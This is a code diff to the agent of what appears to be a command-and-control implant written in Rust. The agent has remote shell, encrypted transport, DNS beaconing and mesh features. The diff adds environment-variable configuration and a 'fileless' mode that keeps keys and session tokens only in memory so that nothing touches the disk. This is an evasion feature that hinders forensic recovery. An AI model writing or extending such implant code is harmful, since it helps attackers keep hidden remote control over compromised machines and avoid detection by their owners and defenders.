@@ -32,17 +32,17 @@ pub mod shell_pty;
 pub struct AgentArgs {
     /// Provisioning gateway, ör. 127.0.0.1:8081. Verilirse transport ve tüm
     /// endpoint bilgileri sunucudan alınır; diğer endpoint argümanları gerekmez.
-    #[arg(long)]
+    #[arg(long, env = "C2_GATEWAY")]
     gateway: Option<String>,
     /// İlk kayıt için enrollment token (diske yazılmaz, sadece bu süreçte).
-    #[arg(long)]
+    #[arg(long, env = "C2_ENROLL")]
     enroll: Option<String>,
     /// Sunucunun verdiği id + session token'ın tutulduğu dosya.
     #[arg(long, default_value = "c2-agent.state")]
     state: std::path::PathBuf,
     /// Sunucunun Noise statik public key'i (hex). Build sirasinda
     /// C2_SERVER_PUBKEY ile de gomulebilir.
-    #[arg(long)]
+    #[arg(long, env = "C2_SERVER_PUBKEY")]
     server_pubkey: Option<String>,
     /// Agent'in kalici statik anahtar dosyasi.
     #[arg(long, default_value = "c2-agent.key")]
@@ -53,9 +53,9 @@ pub struct AgentArgs {
     /// ws://host:port — ws/http modunda gerekli, dns modunda gerekmez
     #[arg(long)]
     server: Option<String>,
-    #[arg(long)]
+    #[arg(long, env = "C2_TOKEN")]
     token: Option<String>,
-    #[arg(long)]
+    #[arg(long, env = "C2_ID")]
     id: Option<String>,
     #[arg(long, value_delimiter = ',')]
     tags: Vec<String>,
@@ -978,7 +978,13 @@ pub async fn run(args: AgentArgs) {
     }
     let token = token.unwrap_or_default();
 
-    let saved = session::load(&args.state);
+    let fileless = std::env::var("C2_FILELESS").ok().as_deref() == Some("1");
+    let memory_keys: Mutex<Option<c2_noise::StaticKeys>> = Mutex::new(None);
+    let saved = if fileless {
+        session::AgentState::default()
+    } else {
+        session::load(&args.state)
+    };
     let mut agent_id = args
         .id
         .clone()
@@ -1023,11 +1029,28 @@ pub async fn run(args: AgentArgs) {
                 std::process::exit(1);
             }
         };
-        let keys = match c2_noise::FileKeyStore::new(&args.key).load_or_create() {
-            Ok(keys) => keys,
-            Err(error) => {
-                eprintln!("agent key: {error}");
-                std::process::exit(1);
+        let keys = if fileless {
+            // Nothing may touch the disk: the identity lives for this run.
+            match memory_keys.lock().expect("keys").as_ref().cloned() {
+                Some(keys) => keys,
+                None => match c2_noise::StaticKeys::generate() {
+                    Ok(keys) => {
+                        *memory_keys.lock().expect("keys") = Some(keys.clone());
+                        keys
+                    }
+                    Err(error) => {
+                        eprintln!("agent key: {error}");
+                        std::process::exit(1);
+                    }
+                },
+            }
+        } else {
+            match c2_noise::FileKeyStore::new(&args.key).load_or_create() {
+                Ok(keys) => keys,
+                Err(error) => {
+                    eprintln!("agent key: {error}");
+                    std::process::exit(1);
+                }
             }
         };
         tracing::debug!(public = %keys.public_hex(), "static identity loaded");
@@ -1067,17 +1090,19 @@ pub async fn run(args: AgentArgs) {
                 hello["token"] = json!(token);
                 tracing::debug!(agent = %agent_id, "agent token issued");
             }
-            session::save(
-                &args.state,
-                &session::AgentState {
-                    id: Some(agent_id.clone()),
-                    session: hello
-                        .get("session")
-                        .and_then(Value::as_str)
-                        .map(str::to_string),
-                    token: hello.get("token").and_then(Value::as_str).map(str::to_string),
-                },
-            );
+            if !fileless {
+                session::save(
+                    &args.state,
+                    &session::AgentState {
+                        id: Some(agent_id.clone()),
+                        session: hello
+                            .get("session")
+                            .and_then(Value::as_str)
+                            .map(str::to_string),
+                        token: hello.get("token").and_then(Value::as_str).map(str::to_string),
+                    },
+                );
+            }
             let config = reply.get("config").cloned().unwrap_or_else(|| reply.clone());
             // Other mesh nodes: adopt each one with the shared credential so
             // any node can serve this agent, and collect their beacon targets.
